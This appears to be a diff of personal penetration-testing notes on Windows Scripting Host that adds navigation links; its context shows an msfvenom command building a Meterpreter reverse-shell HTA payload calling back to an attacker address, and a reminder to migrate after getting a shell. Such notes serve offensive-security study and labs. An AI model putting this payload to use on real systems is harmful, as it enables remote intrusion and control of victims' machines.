@@ -1,3 +1,6 @@
+# Windows Host
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
+
 Windows Scripting Host (WSH)
 
 
@@ -128,3 +131,7 @@ msfvenom -p  windows/meterpreter/reverse_tcp LHOST=10.9.3.61  LPORT=5555 -f hta-
 
 
 migrate after getting shell !!
+
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
